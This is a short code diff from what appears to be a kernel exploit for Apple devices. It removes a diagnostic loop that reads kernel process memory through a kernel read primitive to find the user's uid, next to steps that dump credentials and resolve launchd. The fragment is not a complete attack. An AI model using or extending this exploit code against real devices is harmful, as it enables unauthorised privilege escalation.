@@ -1577,21 +1577,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         }
     }
 
-    // A4: Scan struct proc for all occurrences of value 501 (uid fallback)
-    if (p) {
-        uint8_t procBytes[0x600];
-        memset(procBytes, 0, sizeof(procBytes));
-        krw_kreadbuf(p, procBytes, sizeof(procBytes));
-        for (unsigned off = 0; off + 4 <= sizeof(procBytes); off += 4) {
-            uint32_t word = 0;
-            memcpy(&word, procBytes + off, 4);
-            if (word == currentUID) {
-                fprintf(stderr, "INTEGRAL A4: uid32=%u at proc+%#x\n", word, off);
-                [self append:[NSString stringWithFormat:
-                    @"A4 uid32=%u at proc+%#x", word, off]];
-            }
-        }
-    }
+    // v76: A4 proc dump SKIPPED — it read 0x600 bytes linearly (96 KBULK
+    // windows) for a diagnostic scan that nothing consumes.  v75 proved it
+    // eats 50 windows before code-54 hits, starving A5/A6/B.  The ucred
+    // dump in A3 already has the authoritative uid/euid values.
+    [self append:@"A4 SKIP proc dump elided (saves ~50 ANE loads for A5/B)"];
 
     // A5: Resolve launchd (PID 1)
     uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
